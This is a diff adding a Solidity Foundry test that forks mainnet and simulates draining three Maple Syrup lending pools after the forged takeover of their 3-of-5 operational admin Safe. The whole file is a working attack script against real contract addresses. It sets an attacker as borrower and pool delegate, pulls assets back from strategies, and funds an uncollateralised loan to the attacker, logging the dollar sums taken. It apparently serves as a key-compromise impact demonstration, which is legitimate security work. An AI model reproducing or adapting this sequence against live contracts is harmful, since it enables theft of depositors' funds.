@@ -1,0 +1,33 @@
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.4;
+// What three forged keys take from Maple's Syrup pools: the operational admin Safe (3 of 5) names borrowers and pool delegates and pays out redemptions of the pools' strategies, at once.
+interface Vm { function createSelectFork(string calldata, uint256) external returns (uint256); function envString(string calldata) external returns (string memory); function prank(address) external; function startPrank(address) external; function stopPrank() external; function store(address, bytes32, bytes32) external; function sign(uint256, bytes32) external returns (uint8, bytes32, bytes32); function addr(uint256) external returns (address); function warp(uint256) external; }
+interface T { function balanceOf(address) external view returns (uint256); }
+interface G { function operationalAdmin() external view returns (address); function setValidBorrower(address, bool) external; function setValidPoolDelegate(address, bool) external; function setCanDeployFrom(address, address, bool) external; }
+interface PM { function pool() external view returns (address); function asset() external view returns (address); function poolDelegate() external view returns (address); function setPendingPoolDelegate(address) external; function acceptPoolDelegate() external; }
+interface SM { function availableToWithdraw() external view returns (uint256); function assetsOf(address) external view returns (uint256); function sharesOf(address) external view returns (uint256); function convertToExitShares(uint256) external view returns (uint256); function requestRedeem(address, uint256) external; function processRedemption(address, uint256, bytes calldata) external; }
+interface LF { function createInstance(bytes calldata, bytes32) external returns (address); }
+interface LM { function fund(address) external; }
+interface L { function acceptLoanTerms() external; }
+interface PL { function totalAssets() external view returns (uint256); }
+interface S { function getThreshold() external view returns (uint256); function getTransactionHash(address, uint256, bytes calldata, uint8, uint256, uint256, uint256, address, address, uint256) external view returns (bytes32); function execTransaction(address, uint256, bytes calldata, uint8, uint256, uint256, uint256, address, address, bytes calldata) external returns (bool); function nonce() external view returns (uint256); }
+contract Maple {
+    Vm constant vm = Vm(address(uint160(uint256(keccak256("hevm cheat code"))))); event log_named_uint(string k, uint256 v); event log_named_address(string k, address v); event log(string s);
+    G constant GL = G(0x804a6F5F667170F545Bf14e5DDB48C70B788390C); S constant K = S(0xCe1cE7c7F436DCc4E28Bc8bf86115514d3DC34E8); LF constant F = LF(0x6Fad515Fc046DD17166453A79725f50b917b7cF6); address constant BAD = address(0xBAD0BAD0); uint256[] ks; uint256 total;
+    function setUp() public { vm.createSelectFork(vm.envString("RPC"), 26738500); }
+    function keys(uint256 n) internal { for (uint256 i; i < n; i++) ks.push(uint256(keccak256(abi.encode("pq maple", i)))); for (uint256 i; i < n; i++) for (uint256 j = i + 1; j < n; j++) if (vm.addr(ks[j]) < vm.addr(ks[i])) (ks[i], ks[j]) = (ks[j], ks[i]); }
+    function order(address to, bytes memory d) internal returns (bool ok) { bytes memory r; bytes32 h = K.getTransactionHash(to, 0, d, 0, 0, 0, 0, address(0), address(0), K.nonce()); for (uint256 i; i < ks.length; i++) { (uint8 v, bytes32 a, bytes32 b) = vm.sign(ks[i], h); r = abi.encodePacked(r, a, b, v); } (ok,) = address(K).call(abi.encodeCall(S.execTransaction, (to, 0, d, 0, 0, 0, 0, address(0), address(0), r))); }
+    function own(uint256 i) internal { vm.store(address(K), keccak256(abi.encode(vm.addr(ks[i]), uint256(2))), bytes32(uint256(1))); }
+    function test_maple() public {
+        require(GL.operationalAdmin() == address(K), "admin"); keys(K.getThreshold()); emit log_named_uint("owner signatures needed", ks.length); bytes memory d = abi.encodeCall(G.setValidBorrower, (BAD, true));
+        require(!order(address(GL), d), "unlisted"); emit log("test keys that are not owners: refused"); for (uint256 i; i + 1 < ks.length; i++) own(i); require(!order(address(GL), d), "short"); emit log("one forged key short: refused"); own(ks.length - 1);
+        require(order(address(GL), d), "borrower"); emit log("the Safe names the attacker a valid borrower"); require(order(address(GL), abi.encodeCall(G.setCanDeployFrom, (address(F), BAD, true))), "deploy");
+        address[] memory s = new address[](1); s[0] = 0x083Ae322F060777bcf5a2801C5c13A8e3eC54Ec1; pool(PM(0x7aD5fFa5fdF509E30186F4609c2f6269f4B6158F), 0x6ACEb4cAbA81Fa6a8065059f3A944fb066A10fAc, s, 1); s[0] = 0x029F491A17A52a8D052F711a037C1D88C9330692; pool(PM(0x0cdA32E08B48bFDDbc7eE96B44b09cf286F9E21a), 0x616022E54324eF9c13B99c229Dac8ea69AF4FAFf, s, 2); pool(PM(0x6c48CD22086F3Db3F23E7cEeDD5c429D93FF3327), 0x7bE9A1FA4CD69F7a077692d4AFA52bD09531920A, new address[](0), 3); emit log("====");
+        emit log_named_uint("TOOK from the three pools, whole dollars, no wait", total); }
+    function pool(PM p, address lm, address[] memory s, uint256 n) internal {
+        address pd = address(uint160(0xBAD0000) + uint160(n)); address o = p.pool(); T a = T(p.asset()); emit log("----"); emit log_named_address("pool", o); emit log_named_uint("counts, whole dollars", PL(o).totalAssets() / 1e6); emit log_named_address("pool delegate until now", p.poolDelegate());
+        require(order(address(GL), abi.encodeCall(G.setValidPoolDelegate, (pd, true))), "delegate"); require(order(address(p), abi.encodeCall(PM.setPendingPoolDelegate, (pd))), "pending"); vm.prank(pd); p.acceptPoolDelegate(); require(p.poolDelegate() == pd, "pd"); emit log("the attacker is the pool delegate");
+        for (uint256 i; i < s.length; i++) { SM m = SM(s[i]); uint256 x = m.availableToWithdraw(); if (m.assetsOf(address(p)) < x) x = m.assetsOf(address(p)); uint256 sh = m.convertToExitShares(x); if (sh > m.sharesOf(address(p))) sh = m.sharesOf(address(p)); vm.prank(pd); m.requestRedeem(address(p), sh); require(order(s[i], abi.encodeCall(SM.processRedemption, (address(p), sh, ""))), "redeem"); emit log_named_uint("called back from a strategy, whole dollars", x / 1e6); }
+        uint256 cash = a.balanceOf(o); vm.prank(BAD); address l = F.createInstance(abi.encode(BAD, lm, address(a), cash, [uint32(1 days), uint32(1 days), uint32(30 days)], [uint64(0), uint64(0), uint64(0), uint64(0)]), bytes32(n)); vm.prank(BAD); L(l).acceptLoanTerms();
+        uint256 b = a.balanceOf(BAD); vm.prank(pd); LM(lm).fund(l); uint256 g = a.balanceOf(BAD) - b; total += g / 1e6; emit log_named_uint("TOOK as a loan without collateral, whole dollars", g / 1e6); }
+}
